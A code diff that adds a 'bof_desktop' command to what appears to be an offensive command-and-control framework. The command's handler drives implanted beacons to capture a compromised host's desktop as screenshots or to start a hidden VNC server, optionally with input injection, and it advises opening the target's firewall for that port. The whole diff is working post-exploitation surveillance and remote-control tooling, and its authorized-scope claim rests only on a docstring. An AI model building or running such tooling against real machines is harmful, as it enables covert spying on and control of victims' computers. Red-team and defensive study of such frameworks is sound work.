@@ -407,6 +407,116 @@ class BofMarketplaceCommandSet(LazyOwnCommandSet):
             print_msg(f"    {str(row.get('output', ''))[:400]}")
 
     @cmd2.with_category(command_and_control_category)
+    def do_bof_desktop(self, line: str):
+        """Watch the desktop of a beacon host (MITRE T1113 / T1021.005).
+
+        Usage: bof_desktop <beacon_client_id> snap [scale] [--wait <sec>]
+               bof_desktop <beacon_client_id> serve [port] [--wait <sec>]
+               bof_desktop <beacon_client_id> stop
+
+        snap streams one downscaled grayscale capture back over the
+        beacon channel and saves it as a BMP under sessions/screenshots/.
+        serve arms the RFB 3.8 view-only VNC server inside the beacon
+        (``view`` default, ``full`` adds input injection); connect with
+        vncviewer <rhost>:<port>. stop signals the server down. The BOF
+        is picked from the beacon platform: desktop_vnc (Windows beacon)
+        or desktop_vnc_linux (BlackSandBeacon).
+
+        The engagement stays inside the authorized scope: the VNC port
+        only ever opens on the in-scope rhost the beacon already lives
+        on.
+        """
+        from modules.beacon_history import read_records
+        from modules.bof_delivery import (
+            desktop_bof_for_client,
+            run_bof,
+            save_desktop_capture,
+        )
+
+        tokens = shlex.split(line.strip())
+        wait = 20.0
+        if "--wait" in tokens:
+            index = tokens.index("--wait")
+            if index + 1 >= len(tokens):
+                print_error("--wait needs a number of seconds")
+                return
+            try:
+                wait = float(tokens[index + 1])
+            except ValueError:
+                print_error("--wait needs a number of seconds")
+                return
+            tokens[index : index + 2] = []
+        if len(tokens) < 2:
+            print_msg(
+                "Usage: bof_desktop <beacon_client_id> snap [scale] | serve [port] | stop [--wait <sec>]"
+            )
+            return
+        client_id, mode = tokens[0], tokens[1].lower()
+        extra = [token for token in tokens[2:] if not token.startswith("--")]
+
+        from modules.beacon_config_builder import sanitize_client_id
+
+        clean_id = sanitize_client_id(client_id)
+
+        platform = ""
+        try:
+            rows = read_records(clean_id)
+            for row in reversed(rows):
+                platform = str(row.get("client", "") or "")
+                if platform:
+                    break
+        except Exception:
+            platform = ""
+        bof_name = desktop_bof_for_client(platform)
+        rhost = str(self.params.get("rhost", "") or "")
+
+        if mode == "snap":
+            args = ["snap"] + extra[:1]
+            result = run_bof(bof_name, clean_id, args=args, wait=wait)
+            if not result["delivered"]:
+                print_error(f"C2 rejected or is unreachable: {result['command']}")
+                return
+            record = result.get("result")
+            if not record:
+                print_msg(f"{YELLOW}no capture within {wait:.0f}s — check bof_results {clean_id}{RESET}")
+                return
+            output = str(record.get("output", ""))
+            path = save_desktop_capture(clean_id, output)
+            if path:
+                print_succ(f"desktop capture saved: {GREEN}{path}{RESET}")
+                print_msg("view it with any image viewer (BMP, 8-bit grayscale)")
+            else:
+                print_error("no complete LZDESKTOP1 block in the beacon output:")
+                print_msg(output[:400])
+            return
+        if mode == "serve":
+            args = ["serve"] + extra[:2]
+            result = run_bof(bof_name, clean_id, args=args, wait=wait)
+            if not result["delivered"]:
+                print_error(f"C2 rejected or is unreachable: {result['command']}")
+                return
+            record = result.get("result")
+            if record:
+                print_msg(str(record.get("output", ""))[:800])
+            print_succ(f"VNC serve queued on beacon '{clean_id}' ({bof_name})")
+            if rhost:
+                print_msg(f"connect from the operator host: vncviewer {rhost}:<port>  (scope: {rhost})")
+            print_msg("firewall note: allow the VNC inbound port on the target or run it through the beacon host firewall rule")
+            return
+        if mode == "stop":
+            result = run_bof(bof_name, clean_id, args=["stop"], wait=wait)
+            if not result["delivered"]:
+                print_error(f"C2 rejected or is unreachable: {result['command']}")
+                return
+            record = result.get("result")
+            if record:
+                print_msg(str(record.get("output", ""))[:400])
+            else:
+                print_msg(f"{YELLOW}no stop confirmation within {wait:.0f}s{RESET}")
+            return
+        print_error(f"unknown mode '{mode}' (snap|serve|stop)")
+
+    @cmd2.with_category(command_and_control_category)
     def do_bof_uninstall(self, line: str):
         """Uninstall a BOF and remove its staged file.
 
